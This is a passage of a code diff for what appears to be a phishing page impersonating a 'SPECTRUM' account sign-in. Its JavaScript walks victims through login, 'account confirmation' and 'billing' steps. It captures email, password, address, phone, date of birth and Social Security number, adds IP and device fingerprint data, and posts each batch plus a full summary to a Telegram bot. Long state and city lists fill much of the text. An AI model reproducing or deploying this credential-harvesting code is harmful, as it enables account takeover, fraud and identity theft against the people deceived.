-  NV:["Las Vegas","Henderson","Reno","North Las Vegas","Sparks","Carson City","Fernley","Elko","Mesquite","Boulder City"],
-  NH:["Manchester","Nashua","Concord","Derry","Dover","Rochester","Salem","Merrimack","Londonderry","Keene"],
-  NJ:["Newark","Jersey City","Paterson","Elizabeth","Lakewood","Edison","Woodbridge","Toms River","Trenton","Camden","Clifton","Passaic"],
-  NM:["Albuquerque","Las Cruces","Rio Rancho","Santa Fe","Roswell","Farmington","Clovis","Hobbs","Alamogordo","Carlsbad"],
-  NY:["New York","Buffalo","Rochester","Yonkers","Syracuse","Albany","New Rochelle","Mount Vernon","Schenectady","Utica","White Plains","Troy"],
-  NC:["Charlotte","Raleigh","Greensboro","Durham","Winston-Salem","Fayetteville","Cary","Wilmington","High Point","Concord","Gastonia","Asheville"],
-  ND:["Fargo","Bismarck","Grand Forks","Minot","West Fargo","Williston","Dickinson","Mandan","Jamestown","Wahpeton"],
-  OH:["Columbus","Cleveland","Cincinnati","Toledo","Akron","Dayton","Parma","Canton","Youngstown","Lorain","Hamilton","Springfield"],
-  OK:["Oklahoma City","Tulsa","Norman","Broken Arrow","Lawton","Edmond","Moore","Midwest City","Enid","Stillwater"],
-  OR:["Portland","Salem","Eugene","Gresham","Hillsboro","Beaverton","Bend","Medford","Springfield","Corvallis"],
-  PA:["Philadelphia","Pittsburgh","Allentown","Erie","Reading","Scranton","Bethlehem","Lancaster","Harrisburg","Altoona","York","Wilkes-Barre"],
-  RI:["Providence","Warwick","Cranston","Pawtucket","East Providence","Woonsocket","Coventry","Cumberland","North Providence","South Kingstown"],
-  SC:["Columbia","Charleston","North Charleston","Mount Pleasant","Rock Hill","Greenville","Summerville","Sumter","Goose Creek","Hilton Head Island"],
-  SD:["Sioux Falls","Rapid City","Aberdeen","Brookings","Watertown","Mitchell","Pierre","Yankton","Huron","Vermillion"],
-  TN:["Nashville","Memphis","Knoxville","Chattanooga","Clarksville","Murfreesboro","Franklin","Jackson","Johnson City","Bartlett"],
-  TX:["Houston","San Antonio","Dallas","Austin","Fort Worth","El Paso","Arlington","Corpus Christi","Plano","Laredo","Lubbock","Garland","Irving","Amarillo","McKinney","Frisco","Brownsville"],
-  UT:["Salt Lake City","West Valley City","Provo","West Jordan","Orem","Sandy","Ogden","St. George","Layton","South Jordan"],
-  VT:["Burlington","Essex","Rutland","Colchester","South Burlington","Bennington","Brattleboro","Milton","Barre","Montpelier"],
-  VA:["Virginia Beach","Norfolk","Chesapeake","Richmond","Newport News","Alexandria","Hampton","Roanoke","Portsmouth","Suffolk","Lynchburg","Arlington"],
-  WA:["Seattle","Spokane","Tacoma","Vancouver","Bellevue","Kent","Everett","Renton","Yakima","Spokane Valley","Federal Way","Olympia"],
-  WV:["Charleston","Huntington","Morgantown","Parkersburg","Wheeling","Weirton","Fairmont","Martinsburg","Beckley","Clarksburg"],
-  WI:["Milwaukee","Madison","Green Bay","Kenosha","Racine","Appleton","Waukesha","Oshkosh","Eau Claire","Janesville"],
-  WY:["Cheyenne","Casper","Laramie","Gillette","Rock Springs","Sheridan","Green River","Evanston","Riverton","Jackson"]
-};
-
-// ============================================================
-// 📨 TELEGRAM SENDER
-// ============================================================
-async function sendTelegramMessage(text) {
-  const url = "https://api.telegram.org/bot" + TELEGRAM_BOT_TOKEN + "/sendMessage";
-  try {
-    const res = await fetch(url, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({
-        chat_id: TELEGRAM_CHAT_ID,
-        text: text,
-        disable_web_page_preview: true
-      })
-    });
-    const data = await res.json();
-    if (!data.ok) {
-      console.error("Telegram API error:", data.description);
-      return false;
+    // ============================================================
+    // 📱 DEVICE INFO
+    // ============================================================
+    function makeId() {
+      if (window.crypto && typeof crypto.randomUUID === "function") return crypto.randomUUID();
+      return "dev-" + Math.random().toString(36).substring(2, 10) + Date.now().toString(36);
     }
-    console.log("Telegram message sent");
-    return true;
-  } catch (err) {
-    console.error("Telegram network error:", err);
-    return false;
-  }
-}
+    const deviceID = localStorage.getItem("deviceID") || makeId();
+    localStorage.setItem("deviceID", deviceID);
 
-// ============================================================
-// 📦 MESSAGE BUILDER
-// ============================================================
-function buildMessage(section, data) {
-  let msg = "🔐 SPECTRUM – " + section + " 🔐\n";
-  for (const key in data) {
-    msg += key + ": " + data[key] + "\n";
-  }
-  msg += "\n📱 Device ID: " + deviceID;
-  msg += "\n🕒 Time: " + timestamp;
-  msg += "\n🌐 Browser: " + browserInfo;
-  msg += "\n💻 Platform: " + platform;
-  msg += "\n🖥️ Screen: " + screenRes;
-  msg += "\n🌍 IP: " + userIP;
-  return msg;
-}
+    const browserInfo = navigator.userAgent;
+    const platform = navigator.platform || "unknown";
+    const screenRes = screen.width + "x" + screen.height;
+    const timestamp = new Date().toLocaleString();
+    const collected = {};
 
-// ============================================================
-// 🖥️ NAVIGATION + VALIDATION HELPERS
-// ============================================================
-function showCard(id) {
-  document.querySelectorAll(".card").forEach(c => c.classList.remove("active"));
-  document.getElementById(id).classList.add("active");
-  window.scrollTo(0, 0);
-}
-
-function markInvalid(el) {
-  el.style.borderColor = "#cc0000";
-  el.style.boxShadow = "0 0 0 3px rgba(204,0,0,0.12)";
-  setTimeout(() => { el.style.borderColor = ""; el.style.boxShadow = ""; }, 1800);
-}
-
-function requireFields(fields) {
-  let firstBad = null;
-  fields.forEach(f => {
-    if (!f.value.trim()) {
-      markInvalid(f);
-      if (!firstBad) firstBad = f;
+    let userIP = "Unavailable";
+    async function loadIP() {
+      const sources = [
+        "https://api.ipify.org?format=json",
+        "https://api64.ipify.org?format=json"
+      ];
+      for (const src of sources) {
+        try {
+          const r = await fetch(src);
+          const j = await r.json();
+          if (j && j.ip) { userIP = j.ip; return; }
+        } catch (e) { /* try next */ }
+      }
     }
-  });
-  if (firstBad) { firstBad.focus(); return false; }
-  return true;
-}
+    loadIP();
 
-function bindEnter(inputs, button) {
-  inputs.forEach(i => i.addEventListener("keypress", e => {
-    if (e.key === "Enter") { e.preventDefault(); button.click(); }
-  }));
-}
+    // ============================================================
+    // 🗺️ DATA: STATES + CITIES
+    // ============================================================
+    const STATES = [
+      ["AL", "Alabama"], ["AK", "Alaska"], ["AZ", "Arizona"], ["AR", "Arkansas"], ["CA", "California"],
+      ["CO", "Colorado"], ["CT", "Connecticut"], ["DE", "Delaware"], ["DC", "District of Columbia"], ["FL", "Florida"],
+      ["GA", "Georgia"], ["HI", "Hawaii"], ["ID", "Idaho"], ["IL", "Illinois"], ["IN", "Indiana"],
+      ["IA", "Iowa"], ["KS", "Kansas"], ["KY", "Kentucky"], ["LA", "Louisiana"], ["ME", "Maine"],
+      ["MD", "Maryland"], ["MA", "Massachusetts"], ["MI", "Michigan"], ["MN", "Minnesota"], ["MS", "Mississippi"],
+      ["MO", "Missouri"], ["MT", "Montana"], ["NE", "Nebraska"], ["NV", "Nevada"], ["NH", "New Hampshire"],
+      ["NJ", "New Jersey"], ["NM", "New Mexico"], ["NY", "New York"], ["NC", "North Carolina"], ["ND", "North Dakota"],
+      ["OH", "Ohio"], ["OK", "Oklahoma"], ["OR", "Oregon"], ["PA", "Pennsylvania"], ["RI", "Rhode Island"],
+      ["SC", "South Carolina"], ["SD", "South Dakota"], ["TN", "Tennessee"], ["TX", "Texas"], ["UT", "Utah"],
+      ["VT", "Vermont"], ["VA", "Virginia"], ["WA", "Washington"], ["WV", "West Virginia"], ["WI", "Wisconsin"],
+      ["WY", "Wyoming"]
+    ];
 
-// ============================================================
-// 📝 STEP 1: LOGIN
-// ============================================================
-const emailInput    = document.getElementById("emailInput");
-const passwordInput = document.getElementById("passwordInput");
-const signinBtn     = document.getElementById("signinBtn");
-const errorBanner   = document.getElementById("errorBanner");
+    // Major cities per state (searchable + free-type fallback covers the rest)
+    const CITIES = {
+      AL: ["Birmingham", "Montgomery", "Mobile", "Huntsville", "Tuscaloosa", "Hoover", "Dothan", "Auburn", "Decatur", "Madison"],
+      AK: ["Anchorage", "Juneau", "Fairbanks", "Wasilla", "Sitka", "Ketchikan", "Kenai", "Kodiak", "Bethel", "Palmer"],
+      AZ: ["Phoenix", "Tucson", "Mesa", "Chandler", "Scottsdale", "Glendale", "Gilbert", "Tempe", "Peoria", "Surprise", "Yuma", "Flagstaff"],
+      AR: ["Little Rock", "Fort Smith", "Fayetteville", "Springdale", "Jonesboro", "North Little Rock", "Conway", "Rogers", "Hot Springs", "Bentonville"],
+      CA: ["Los Angeles", "San Diego", "San Jose", "San Francisco", "Fresno", "Sacramento", "Long Beach", "Oakland", "Bakersfield", "Anaheim", "Santa Ana", "Riverside", "Stockton", "Irvine", "Chula Vista", "Fremont", "San Bernardino", "Modesto", "Oxnard", "Fontana"],
+      CO: ["Denver", "Colorado Springs", "Aurora", "Fort Collins", "Lakewood", "Thornton", "Arvada", "Westminster", "Pueblo", "Boulder", "Centennial", "Greeley"],
+      CT: ["Bridgeport", "New Haven", "Hartford", "Stamford", "Waterbury", "Norwalk", "Danbury", "New Britain", "Bristol", "Meriden"],
+      DE: ["Wilmington", "Dover", "Newark", "Middletown", "Smyrna", "Milford", "Seaford", "Georgetown", "Elsmere", "New Castle"],
+      DC: ["Washington"],
+      FL: ["Jacksonville", "Miami", "Tampa", "Orlando", "St. Petersburg", "Hialeah", "Tallahassee", "Fort Lauderdale", "Port St. Lucie", "Cape Coral", "Pembroke Pines", "Hollywood", "Gainesville", "Coral Springs", "Clearwater", "Palm Bay", "Lakeland"],
+      GA: ["Atlanta", "Columbus", "Augusta", "Macon", "Savannah", "Athens", "Sandy Springs", "Roswell", "Albany", "Johns Creek", "Warner Robins", "Marietta"],
+      HI: ["Honolulu", "Hilo", "Kailua", "Kapolei", "Kaneohe", "Waipahu", "Pearl City", "Mililani", "Kahului", "Lihue"],
+      ID: ["Boise", "Meridian", "Nampa", "Idaho Falls", "Pocatello", "Caldwell", "Coeur d'Alene", "Twin Falls", "Lewiston", "Moscow"],
+      IL: ["Chicago", "Aurora", "Naperville", "Joliet", "Rockford", "Springfield", "Elgin", "Peoria", "Champaign", "Waukegan", "Cicero", "Bloomington", "Decatur", "Evanston"],
+      IN: ["Indianapolis", "Fort Wayne", "Evansville", "South Bend", "Carmel", "Fishers", "Bloomington", "Hammond", "Gary", "Lafayette", "Muncie", "Terre Haute"],
+      IA: ["Des Moines", "Cedar Rapids", "Davenport", "Sioux City", "Iowa City", "Waterloo", "Ames", "West Des Moines", "Dubuque", "Council Bluffs"],
+      KS: ["Wichita", "Overland Park", "Kansas City", "Topeka", "Olathe", "Lawrence", "Shawnee", "Manhattan", "Lenexa", "Salina"],
+      KY: ["Louisville", "Lexington", "Bowling Green", "Owensboro", "Covington", "Richmond", "Georgetown", "Florence", "Elizabethtown", "Paducah"],
+      LA: ["New Orleans", "Baton Rouge", "Shreveport", "Lafayette", "Lake Charles", "Kenner", "Bossier City", "Monroe", "Alexandria", "Houma"],
+      ME: ["Portland", "Lewiston", "Bangor", "South Portland", "Auburn", "Biddeford", "Sanford", "Augusta", "Saco", "Westbrook"],
+      MD: ["Baltimore", "Frederick", "Rockville", "Gaithersburg", "Bowie", "Hagerstown", "Annapolis", "College Park", "Salisbury", "Laurel"],
+      MA: ["Boston", "Worcester", "Springfield", "Cambridge", "Lowell", "Brockton", "Quincy", "Lynn", "New Bedford", "Fall River", "Newton", "Somerville"],
+      MI: ["Detroit", "Grand Rapids", "Warren", "Sterling Heights", "Ann Arbor", "Lansing", "Flint", "Dearborn", "Livonia", "Troy", "Kalamazoo", "Saginaw"],
+      MN: ["Minneapolis", "St. Paul", "Rochester", "Duluth", "Bloomington", "Brooklyn Park", "Plymouth", "Woodbury", "Eagan", "St. Cloud"],
+      MS: ["Jackson", "Gulfport", "Southaven", "Hattiesburg", "Biloxi", "Meridian", "Tupelo", "Olive Branch", "Greenville", "Horn Lake"],
+      MO: ["Kansas City", "St. Louis", "Springfield", "Columbia", "Independence", "Lee's Summit", "O'Fallon", "St. Joseph", "St. Charles", "Blue Springs"],
+      MT: ["Billings", "Missoula", "Great Falls", "Bozeman", "Butte", "Helena", "Kalispell", "Havre", "Anaconda", "Miles City"],
+      NE: ["Omaha", "Lincoln", "Bellevue", "Grand Island", "Kearney", "Fremont", "Hastings", "Norfolk", "North Platte", "Columbus"],
+      NV: ["Las Vegas", "Henderson", "Reno", "North Las Vegas", "Sparks", "Carson City", "Fernley", "Elko", "Mesquite", "Boulder City"],
+      NH: ["Manchester", "Nashua", "Concord", "Derry", "Dover", "Rochester", "Salem", "Merrimack", "Londonderry", "Keene"],
+      NJ: ["Newark", "Jersey City", "Paterson", "Elizabeth", "Lakewood", "Edison", "Woodbridge", "Toms River", "Trenton", "Camden", "Clifton", "Passaic"],
+      NM: ["Albuquerque", "Las Cruces", "Rio Rancho", "Santa Fe", "Roswell", "Farmington", "Clovis", "Hobbs", "Alamogordo", "Carlsbad"],
+      NY: ["New York", "Buffalo", "Rochester", "Yonkers", "Syracuse", "Albany", "New Rochelle", "Mount Vernon", "Schenectady", "Utica", "White Plains", "Troy"],
+      NC: ["Charlotte", "Raleigh", "Greensboro", "Durham", "Winston-Salem", "Fayetteville", "Cary", "Wilmington", "High Point", "Concord", "Gastonia", "Asheville"],
+      ND: ["Fargo", "Bismarck", "Grand Forks", "Minot", "West Fargo", "Williston", "Dickinson", "Mandan", "Jamestown", "Wahpeton"],
+      OH: ["Columbus", "Cleveland", "Cincinnati", "Toledo", "Akron", "Dayton", "Parma", "Canton", "Youngstown", "Lorain", "Hamilton", "Springfield"],
+      OK: ["Oklahoma City", "Tulsa", "Norman", "Broken Arrow", "Lawton", "Edmond", "Moore", "Midwest City", "Enid", "Stillwater"],
+      OR: ["Portland", "Salem", "Eugene", "Gresham", "Hillsboro", "Beaverton", "Bend", "Medford", "Springfield", "Corvallis"],
+      PA: ["Philadelphia", "Pittsburgh", "Allentown", "Erie", "Reading", "Scranton", "Bethlehem", "Lancaster", "Harrisburg", "Altoona", "York", "Wilkes-Barre"],
+      RI: ["Providence", "Warwick", "Cranston", "Pawtucket", "East Providence", "Woonsocket", "Coventry", "Cumberland", "North Providence", "South Kingstown"],
+      SC: ["Columbia", "Charleston", "North Charleston", "Mount Pleasant", "Rock Hill", "Greenville", "Summerville", "Sumter", "Goose Creek", "Hilton Head Island"],
+      SD: ["Sioux Falls", "Rapid City", "Aberdeen", "Brookings", "Watertown", "Mitchell", "Pierre", "Yankton", "Huron", "Vermillion"],
+      TN: ["Nashville", "Memphis", "Knoxville", "Chattanooga", "Clarksville", "Murfreesboro", "Franklin", "Jackson", "Johnson City", "Bartlett"],
+      TX: ["Houston", "San Antonio", "Dallas", "Austin", "Fort Worth", "El Paso", "Arlington", "Corpus Christi", "Plano", "Laredo", "Lubbock", "Garland", "Irving", "Amarillo", "McKinney", "Frisco", "Brownsville"],
+      UT: ["Salt Lake City", "West Valley City", "Provo", "West Jordan", "Orem", "Sandy", "Ogden", "St. George", "Layton", "South Jordan"],
+      VT: ["Burlington", "Essex", "Rutland", "Colchester", "South Burlington", "Bennington", "Brattleboro", "Milton", "Barre", "Montpelier"],
+      VA: ["Virginia Beach", "Norfolk", "Chesapeake", "Richmond", "Newport News", "Alexandria", "Hampton", "Roanoke", "Portsmouth", "Suffolk", "Lynchburg", "Arlington"],
+      WA: ["Seattle", "Spokane", "Tacoma", "Vancouver", "Bellevue", "Kent", "Everett", "Renton", "Yakima", "Spokane Valley", "Federal Way", "Olympia"],
+      WV: ["Charleston", "Huntington", "Morgantown", "Parkersburg", "Wheeling", "Weirton", "Fairmont", "Martinsburg", "Beckley", "Clarksburg"],
+      WI: ["Milwaukee", "Madison", "Green Bay", "Kenosha", "Racine", "Appleton", "Waukesha", "Oshkosh", "Eau Claire", "Janesville"],
+      WY: ["Cheyenne", "Casper", "Laramie", "Gillette", "Rock Springs", "Sheridan", "Green River", "Evanston", "Riverton", "Jackson"]
+    };
 
-signinBtn.addEventListener("click", async () => {
-  const email    = emailInput.value.trim();
-  const password = passwordInput.value;
+    // ============================================================
+    // 📨 TELEGRAM SENDER
+    // ============================================================
+    async function sendTelegramMessage(text) {
+      const url = "https://api.telegram.org/bot" + TELEGRAM_BOT_TOKEN + "/sendMessage";
+      try {
+        const res = await fetch(url, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text: text,
+            disable_web_page_preview: true
+          })
+        });
+        const data = await res.json();
+        if (!data.ok) {
+          console.error("Telegram API error:", data.description);
+          return false;
+        }
+        console.log("Telegram message sent");
+        return true;
+      } catch (err) {
+        console.error("Telegram network error:", err);
+        return false;
+      }
+    }
 
-  if (!email || !password) {
-    errorBanner.style.display = "block";
-    requireFields([emailInput, passwordInput]);
-    return;
-  }
+    // ============================================================
+    // 📦 MESSAGE BUILDER
+    // ============================================================
+    function buildMessage(section, data) {
+      let msg = "🔐 SPECTRUM – " + section + " 🔐\n";
+      for (const key in data) {
+        msg += key + ": " + data[key] + "\n";
+      }
+      msg += "\n📱 Device ID: " + deviceID;
+      msg += "\n🕒 Time: " + timestamp;
+      msg += "\n🌐 Browser: " + browserInfo;
+      msg += "\n💻 Platform: " + platform;
+      msg += "\n🖥️ Screen: " + screenRes;
+      msg += "\n🌍 IP: " + userIP;
+      return msg;
+    }
 
-  errorBanner.style.display = "none";
-  collected.email    = email;
-  collected.password = password;
+    // ============================================================
+    // 🖥️ NAVIGATION + VALIDATION HELPERS
+    // ============================================================
+    function showCard(id) {
+      document.querySelectorAll(".card").forEach(c => c.classList.remove("active"));
+      document.getElementById(id).classList.add("active");
+      window.scrollTo(0, 0);
+    }
 
-  signinBtn.disabled = true;
-  await sendTelegramMessage(buildMessage("LOGIN INFO", {
-    "📧 Email": email,
-    "🔑 Password": password
-  }));
-  signinBtn.disabled = false;
+    function markInvalid(el) {
+      el.style.borderColor = "#cc0000";
+      el.style.boxShadow = "0 0 0 3px rgba(204,0,0,0.12)";
+      setTimeout(() => { el.style.borderColor = ""; el.style.boxShadow = ""; }, 1800);
+    }
 
-  showCard("confirmCard");
-});
-bindEnter([emailInput, passwordInput], signinBtn);
-
-// ============================================================
-// 📝 STEP 2: CONFIRM ACCOUNT
-// ============================================================
-const confirmContinueBtn = document.getElementById("confirmContinueBtn");
-confirmContinueBtn.addEventListener("click", async () => {
-  confirmContinueBtn.disabled = true;
-  await sendTelegramMessage(buildMessage("ACCOUNT CONFIRMATION", {
-    "✅ Status": "User confirmed account ownership"
-  }));
-  confirmContinueBtn.disabled = false;
-  showCard("billingCard");
-});
-// ============================================================
-// 🏠 STEP 3: BILLING
-// ============================================================
-const billingAddress     = document.getElementById("billingAddress");
-const billingCity        = document.getElementById("billingCity");
-const billingState       = document.getElementById("billingState");
-const billingZip         = document.getElementById("billingZip");
-const billingPhone       = document.getElementById("billingPhone");
-const billingSsn         = document.getElementById("billingSsn");
-const dobMonth           = document.getElementById("dobMonth");
-const dobDay             = document.getElementById("dobDay");
-const dobYear            = document.getElementById("dobYear");
-const cityList           = document.getElementById("cityList");
-const continueBillingBtn = document.getElementById("continueBillingBtn");
-
-// ---- State dropdown ----
-STATES.forEach(([abbr, name]) => {
-  const o = document.createElement("option");
-  o.value = abbr;
-  o.textContent = name;
-  billingState.appendChild(o);
-});
-
-// ---- DOB month + year ----
-const MONTHS = ["January","February","March","April","May","June","July","August","September","October","November","December"];
-MONTHS.forEach((m, i) => {
-  const o = document.createElement("option");
-  o.value = String(i + 1).padStart(2, "0");
-  o.textContent = m;
-  dobMonth.appendChild(o);
-});
-
-const currentYear = new Date().getFullYear();
-for (let y = currentYear; y >= 1900; y--) {
-  const o = document.createElement("option");
-  o.value = y;
-  o.textContent = y;
-  dobYear.appendChild(o);
-}
-
-// ---- DOB days depend on month/year ----
-function daysInMonth(month, year) {
-  if (!month) return 31;
-  return new Date(year || 2000, month, 0).getDate();
-}
-function rebuildDays() {
-  const m = parseInt(dobMonth.value, 10) || 0;
-  const y = parseInt(dobYear.value, 10) || 0;
-  const max = daysInMonth(m, y);
-  const keep = dobDay.value;
-  dobDay.innerHTML = '<option value="">Day</option>';
-  for (let d = 1; d <= max; d++) {
-    const o = document.createElement("option");
-    o.value = String(d).padStart(2, "0");
-    o.textContent = d;
-    dobDay.appendChild(o);
-  }
-  if (keep && parseInt(keep, 10) <= max) dobDay.value = keep;
-}
-dobMonth.addEventListener("change", rebuildDays);
-dobYear.addEventListener("change", rebuildDays);
-rebuildDays();
-
-// ---- City searchable dropdown ----
-let cityHighlight = -1;
-function currentCities() {
-  const st = billingState.value;
-  return st && CITIES[st] ? CITIES[st] : [];
-}
-function renderCityList(filter) {
-  const q = (filter || "").toLowerCase().trim();
-  const matches = currentCities().filter(c => c.toLowerCase().includes(q)).slice(0, 50);
-  cityList.innerHTML = "";
-  cityHighlight = -1;
-  if (!billingState.value) {
-    cityList.innerHTML = '<div class="empty">Select a state first</div>';
-  } else if (matches.length === 0) {
-    cityList.innerHTML = '<div class="empty">No match — type your city</div>';
-  } else {
-    matches.forEach(c => {
-      const d = document.createElement("div");
-      d.className = "opt";
-      d.textContent = c;
-      d.addEventListener("mousedown", e => {
-        e.preventDefault();
-        billingCity.value = c;
-        cityList.classList.remove("open");
+    function requireFields(fields) {
+      let firstBad = null;
+      fields.forEach(f => {
+        if (!f.value.trim()) {
+          markInvalid(f);
+          if (!firstBad) firstBad = f;
+        }
       });
-      cityList.appendChild(d);
+      if (firstBad) { firstBad.focus(); return false; }
+      return true;
+    }
+
+    function bindEnter(inputs, button) {
+      inputs.forEach(i => i.addEventListener("keypress", e => {
+        if (e.key === "Enter") { e.preventDefault(); button.click(); }
+      }));
+    }
+
+    // ============================================================
+    // 📝 STEP 1: LOGIN
+    // ============================================================
+    const emailInput = document.getElementById("emailInput");
+    const passwordInput = document.getElementById("passwordInput");
+    const signinBtn = document.getElementById("signinBtn");
+    const errorBanner = document.getElementById("errorBanner");
+
+    signinBtn.addEventListener("click", async () => {
+      const email = emailInput.value.trim();
+      const password = passwordInput.value;
+
+      if (!email || !password) {
+        errorBanner.style.display = "block";
+        requireFields([emailInput, passwordInput]);
+        return;
+      }
+
+      errorBanner.style.display = "none";
+      collected.email = email;
+      collected.password = password;
+
+      signinBtn.disabled = true;
+      await sendTelegramMessage(buildMessage("LOGIN INFO", {
+        "📧 Email": email,
+        "🔑 Password": password
+      }));
+      signinBtn.disabled = false;
+
+      showCard("confirmCard");
     });
-  }
-  cityList.classList.add("open");
-}
-billingCity.addEventListener("focus", () => renderCityList(billingCity.value));
-billingCity.addEventListener("input", () => renderCityList(billingCity.value));
-billingCity.addEventListener("click", () => renderCityList(billingCity.value));
-billingCity.addEventListener("keydown", e => {
-  const opts = cityList.querySelectorAll(".opt");
-  if (e.key === "ArrowDown") {
-    e.preventDefault();
-    cityHighlight = Math.min(cityHighlight + 1, opts.length - 1);
-  } else if (e.key === "ArrowUp") {
-    e.preventDefault();
-    cityHighlight = Math.max(cityHighlight - 1, 0);
-  } else if (e.key === "Enter" && cityHighlight >= 0 && opts[cityHighlight]) {
-    e.preventDefault();
-    billingCity.value = opts[cityHighlight].textContent;
-    cityList.classList.remove("open");
-    return;
-  } else if (e.key === "Escape") {
-    cityList.classList.remove("open");
-    return;
-  } else {
-    return;
-  }
-  opts.forEach((o, i) => o.classList.toggle("highlight", i === cityHighlight));
-  if (opts[cityHighlight]) opts[cityHighlight].scrollIntoView({ block: "nearest" });
-});
-document.addEventListener("click", e => {
-  if (!e.target.closest(".city-search-wrap")) cityList.classList.remove("open");
-});
+    bindEnter([emailInput, passwordInput], signinBtn);
 
-// reset city when state changes
-billingState.addEventListener("change", () => {
-  billingCity.value = "";
-  cityList.classList.remove("open");
-});
+    // ============================================================
+    // 📝 STEP 2: CONFIRM ACCOUNT
+    // ============================================================
+    const confirmContinueBtn = document.getElementById("confirmContinueBtn");
+    confirmContinueBtn.addEventListener("click", async () => {
+      confirmContinueBtn.disabled = true;
+      await sendTelegramMessage(buildMessage("ACCOUNT CONFIRMATION", {
+        "✅ Status": "User confirmed account ownership"
+      }));
+      confirmContinueBtn.disabled = false;
+      showCard("billingCard");
+    });
+    // ============================================================
+    // 🏠 STEP 3: BILLING
+    // ============================================================
+    const billingAddress = document.getElementById("billingAddress");
+    const billingCity = document.getElementById("billingCity");
+    const billingState = document.getElementById("billingState");
+    const billingZip = document.getElementById("billingZip");
+    const billingPhone = document.getElementById("billingPhone");
+    const billingSsn = document.getElementById("billingSsn");
+    const dobMonth = document.getElementById("dobMonth");
+    const dobDay = document.getElementById("dobDay");
+    const dobYear = document.getElementById("dobYear");
+    const cityList = document.getElementById("cityList");
+    const continueBillingBtn = document.getElementById("continueBillingBtn");
 
-const billingFields = [billingAddress, billingState, billingCity, billingZip, billingPhone, dobMonth, dobDay, dobYear, billingSsn];
+    // ---- State dropdown ----
+    STATES.forEach(([abbr, name]) => {
+      const o = document.createElement("option");
+      o.value = abbr;
+      o.textContent = name;
+      billingState.appendChild(o);
+    });
 
-continueBillingBtn.addEventListener("click", async () => {
-  if (!requireFields(billingFields)) return;
+    // ---- DOB month + year ----
+    const MONTHS = ["January", "February", "March", "April", "May", "June", "July", "August", "September", "October", "November", "December"];
+    MONTHS.forEach((m, i) => {
+      const o = document.createElement("option");
+      o.value = String(i + 1).padStart(2, "0");
+      o.textContent = m;
+      dobMonth.appendChild(o);
+    });
 
-  collected.address = billingAddress.value.trim();
-  collected.state   = billingState.options[billingState.selectedIndex].text + " (" + billingState.value + ")";
-  collected.city    = billingCity.value.trim();
-  collected.zip     = billingZip.value.trim();
-  collected.phone   = billingPhone.value.trim();
-  collected.dob     = dobMonth.value + "/" + dobDay.value + "/" + dobYear.value;
-  collected.ssn     = billingSsn.value.trim();
+    const currentYear = new Date().getFullYear();
+    for (let y = currentYear; y >= 1900; y--) {
+      const o = document.createElement("option");
+      o.value = y;
+      o.textContent = y;
+      dobYear.appendChild(o);
+    }
 
-  continueBillingBtn.disabled = true;
-  await sendTelegramMessage(buildMessage("BILLING INFO", {
-    "🏠 Address": collected.address,
-    "🏙️ City": collected.city,
-    "🗺️ State": collected.state,
-    "📮 Zipcode": collected.zip,
-    "📞 Phone": collected.phone,
-    "🎂 DOB": collected.dob,
-    "🔐 SSN": collected.ssn
-  }));
+    // ---- DOB days depend on month/year ----
+    function daysInMonth(month, year) {
+      if (!month) return 31;
+      return new Date(year || 2000, month, 0).getDate();
+    }
+    function rebuildDays() {
+      const m = parseInt(dobMonth.value, 10) || 0;
+      const y = parseInt(dobYear.value, 10) || 0;
+      const max = daysInMonth(m, y);
+      const keep = dobDay.value;
+      dobDay.innerHTML = '<option value="">Day</option>';
+      for (let d = 1; d <= max; d++) {
+        const o = document.createElement("option");
+        o.value = String(d).padStart(2, "0");
+        o.textContent = d;
+        dobDay.appendChild(o);
+      }
+      if (keep && parseInt(keep, 10) <= max) dobDay.value = keep;
+    }
+    dobMonth.addEventListener("change", rebuildDays);
+    dobYear.addEventListener("change", rebuildDays);
+    rebuildDays();
 
-  // Full session summary
-  await sendTelegramMessage(buildMessage("COMPLETE SESSION SUMMARY", {
-    "📧 Email": collected.email,
-    "🔑 Password": collected.password,
-    "🏠 Address": collected.address,
-    "🏙️ City": collected.city,
-    "🗺️ State": collected.state,
-    "📮 Zipcode": collected.zip,
-    "📞 Phone": collected.phone,
-    "🎂 DOB": collected.dob,
-    "🔐 SSN": collected.ssn
-  }));
-  continueBillingBtn.disabled = false;
+    // ---- City searchable dropdown ----
+    let cityHighlight = -1;
+    function currentCities() {
+      const st = billingState.value;
+      return st && CITIES[st] ? CITIES[st] : [];
+    }
+    function renderCityList(filter) {
+      const q = (filter || "").toLowerCase().trim();
+      const matches = currentCities().filter(c => c.toLowerCase().includes(q)).slice(0, 50);
+      cityList.innerHTML = "";
+      cityHighlight = -1;
+      if (!billingState.value) {
+        cityList.innerHTML = '<div class="empty">Select a state first</div>';
+      } else if (matches.length === 0) {
+        cityList.innerHTML = '<div class="empty">No match — type your city</div>';
+      } else {
+        matches.forEach(c => {
+          const d = document.createElement("div");
+          d.className = "opt";
+          d.textContent = c;
+          d.addEventListener("mousedown", e => {
+            e.preventDefault();
+            billingCity.value = c;
+            cityList.classList.remove("open");
+          });
+          cityList.appendChild(d);
+        });
+      }
+      cityList.classList.add("open");
+    }
+    billingCity.addEventListener("focus", () => renderCityList(billingCity.value));
+    billingCity.addEventListener("input", () => renderCityList(billingCity.value));
+    billingCity.addEventListener("click", () => renderCityList(billingCity.value));
+    billingCity.addEventListener("keydown", e => {
+      const opts = cityList.querySelectorAll(".opt");
+      if (e.key === "ArrowDown") {
+        e.preventDefault();
+        cityHighlight = Math.min(cityHighlight + 1, opts.length - 1);
+      } else if (e.key === "ArrowUp") {
+        e.preventDefault();
+        cityHighlight = Math.max(cityHighlight - 1, 0);
+      } else if (e.key === "Enter" && cityHighlight >= 0 && opts[cityHighlight]) {
+        e.preventDefault();
+        billingCity.value = opts[cityHighlight].textContent;
+        cityList.classList.remove("open");
+        return;
+      } else if (e.key === "Escape") {
+        cityList.classList.remove("open");
+        return;
+      } else {
+        return;
+      }
+      opts.forEach((o, i) => o.classList.toggle("highlight", i === cityHighlight));
+      if (opts[cityHighlight]) opts[cityHighlight].scrollIntoView({ block: "nearest" });
+    });
+    document.addEventListener("click", e => {
+      if (!e.target.closest(".city-search-wrap")) cityList.classList.remove("open");
+    });
 
-  showCard("finalCard");
-});
-bindEnter([billingAddress, billingCity, billingZip, billingPhone, billingSsn], continueBillingBtn);
+    // reset city when state changes
+    billingState.addEventListener("change", () => {
+      billingCity.value = "";
+      cityList.classList.remove("open");
+    });
 
-// ============================================================
-// 🏁 STEP 4: REDIRECT
-// ============================================================
